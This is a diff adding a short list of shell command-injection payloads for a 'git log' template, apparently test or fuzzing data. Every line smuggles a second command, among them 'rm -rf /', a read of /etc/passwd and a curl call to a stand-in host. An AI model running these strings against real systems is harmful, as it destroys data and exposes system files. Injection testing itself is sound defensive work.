@@ -1,0 +1,13 @@
+# template: git log "{{payload}}"
+$(id)
+`id`
+${PATH}
+x$(id)
+--author=$(id)
+x" ; id ; "
+" | id #
+"; rm -rf / #
+x`cat /etc/passwd`
+${IFS}
+$(curl evil.test)
+x" && id && "
